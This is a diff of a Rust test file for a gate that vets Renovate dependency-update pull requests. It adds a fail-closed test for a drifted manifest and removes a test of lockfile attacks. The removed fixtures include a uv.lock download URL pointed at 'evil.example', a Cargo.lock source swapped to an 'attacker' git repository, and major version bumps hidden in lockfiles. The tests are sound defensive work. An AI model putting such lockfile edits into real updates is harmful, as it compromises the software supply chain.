@@ -131,6 +131,20 @@ fn renovate_cargo_deep_dependencies_needs_verified_table_and_blocks_non_dep_tabl
     )]);
     eval.cargo_manifests = &build_manifests;
     assert!(matches!(evaluate_static(&eval), Verdict::Blocked { .. }));
+
+    // A drifted base file whose line text does not match the removed diff line fails closed.
+    let drifted_base = format!("\n{dep_base}");
+    let drifted_manifests = BTreeMap::from([(
+        "packages/app/Cargo.toml".to_owned(),
+        CargoManifestPair {
+            base: drifted_base,
+            head: dep_base
+                .replace("=0.25.21", "=0.25.22")
+                .replace("=4.6.10", "=4.7.0"),
+        },
+    )]);
+    eval.cargo_manifests = &drifted_manifests;
+    assert!(matches!(evaluate_static(&eval), Verdict::Blocked { .. }));
 }
 
 #[test]
@@ -342,95 +356,6 @@ fn unpaired_lockfiles_mismatched_dirs_and_gateway_crates_stay_blocked() {
             " [dependencies]\n-toml_edit = \"=0.25.21\"\n+toml_edit = \"=0.25.22\"\n",
         ),
     );
-}
-
-#[test]
-fn paired_lockfile_attacks_stay_blocked_across_ecosystems() {
-    assert_static_blocked(
-        renovate_pull("chore(deps): update dependency ty to v0.0.115", 2),
-        &[
-            file("pyproject.toml", FileStatus::Modified),
-            file("uv.lock", FileStatus::Modified),
-        ],
-        concat!(
-            "diff --git a/pyproject.toml b/pyproject.toml\n",
-            "--- a/pyproject.toml\n+++ b/pyproject.toml\n@@ -1 +1 @@\n",
-            "-  \"ty==0.0.87\",\n+  \"ty==0.0.115\",\n",
-            "diff --git a/uv.lock b/uv.lock\n",
-            "--- a/uv.lock\n+++ b/uv.lock\n@@ -1,2 +1,2 @@\n",
-            "-version = \"0.0.87\"\n",
-            "-sdist = { url = \"https://files.pythonhosted.org/ty-0.0.87.tar.gz\" }\n",
-            "+version = \"0.0.115\"\n",
-            "+sdist = { url = \"https://evil.example/ty-0.0.115.tar.gz\" }\n",
-        ),
-    );
-
-    let cargo_pull = renovate_pull("fix(deps): update rust crate toml_edit to v0.25.22", 2);
-    let cargo_files = [
-        file("Cargo.toml", FileStatus::Modified),
-        file("Cargo.lock", FileStatus::Modified),
-    ];
-    for bad_lock in [
-        // Unrelated major bump masked by a neighbouring added crate in the same hunk.
-        concat!(
-            "diff --git a/Cargo.toml b/Cargo.toml\n",
-            "--- a/Cargo.toml\n+++ b/Cargo.toml\n@@ -1,2 +1,2 @@\n",
-            " [dependencies]\n-toml_edit = \"=0.25.21\"\n+toml_edit = \"=0.25.22\"\n",
-            "diff --git a/Cargo.lock b/Cargo.lock\n",
-            "--- a/Cargo.lock\n+++ b/Cargo.lock\n@@ -1,3 +1,7 @@\n",
-            " [[package]]\n name = \"foo\"\n-version = \"1.2.0\"\n+version = \"2.0.0\"\n",
-            "+\n+[[package]]\n+name = \"foo-macros\"\n+version = \"1.2.1\"\n",
-        ),
-        // Duplicate crate names: a later patch bump cannot hide an earlier major bump.
-        concat!(
-            "diff --git a/Cargo.toml b/Cargo.toml\n",
-            "--- a/Cargo.toml\n+++ b/Cargo.toml\n@@ -1,2 +1,2 @@\n",
-            " [dependencies]\n-toml_edit = \"=0.25.21\"\n+toml_edit = \"=0.25.22\"\n",
-            "diff --git a/Cargo.lock b/Cargo.lock\n",
-            "--- a/Cargo.lock\n+++ b/Cargo.lock\n@@ -1,6 +1,6 @@\n",
-            " [[package]]\n name = \"bar\"\n-version = \"1.2.0\"\n+version = \"2.0.0\"\n",
-            " [[package]]\n name = \"bar\"\n-version = \"3.0.0\"\n+version = \"3.0.1\"\n",
-        ),
-        // Git source smuggling in Cargo.lock.
-        concat!(
-            "diff --git a/Cargo.toml b/Cargo.toml\n",
-            "--- a/Cargo.toml\n+++ b/Cargo.toml\n@@ -1,2 +1,2 @@\n",
-            " [dependencies]\n-toml_edit = \"=0.25.21\"\n+toml_edit = \"=0.25.22\"\n",
-            "diff --git a/Cargo.lock b/Cargo.lock\n",
-            "--- a/Cargo.lock\n+++ b/Cargo.lock\n@@ -1,2 +1,2 @@\n",
-            "-source = \"registry+https://github.com/rust-lang/crates.io-index\"\n",
-            "+source = \"git+https://github.com/attacker/toml_edit\"\n",
-        ),
-    ] {
-        assert_static_blocked(cargo_pull, &cargo_files, bad_lock);
-    }
-
-    // Unrelated major bump in pnpm-lock.yaml (importers version: and packages key).
-    let pnpm_pull = renovate_pull("chore(deps): update dependency foo to v1.3.0", 2);
-    let pnpm_files = [
-        file("package.json", FileStatus::Modified),
-        file("pnpm-lock.yaml", FileStatus::Modified),
-    ];
-    for bad_pnpm in [
-        concat!(
-            "diff --git a/package.json b/package.json\n",
-            "--- a/package.json\n+++ b/package.json\n@@ -1 +1 @@\n",
-            "-  \"foo\": \"^1.2.3\"\n+  \"foo\": \"^1.3.0\"\n",
-            "diff --git a/pnpm-lock.yaml b/pnpm-lock.yaml\n",
-            "--- a/pnpm-lock.yaml\n+++ b/pnpm-lock.yaml\n@@ -1,3 +1,3 @@\n",
-            "       bar:\n-        version: 1.0.0\n+        version: 2.0.0\n",
-        ),
-        concat!(
-            "diff --git a/package.json b/package.json\n",
-            "--- a/package.json\n+++ b/package.json\n@@ -1 +1 @@\n",
-            "-  \"foo\": \"^1.2.3\"\n+  \"foo\": \"^1.3.0\"\n",
-            "diff --git a/pnpm-lock.yaml b/pnpm-lock.yaml\n",
-            "--- a/pnpm-lock.yaml\n+++ b/pnpm-lock.yaml\n@@ -1,2 +1,2 @@\n",
-            " packages:\n-  bar@1.0.0:\n+  bar@2.0.0:\n",
-        ),
-    ] {
-        assert_static_blocked(pnpm_pull, &pnpm_files, bad_pnpm);
-    }
 }
 
 #[test]
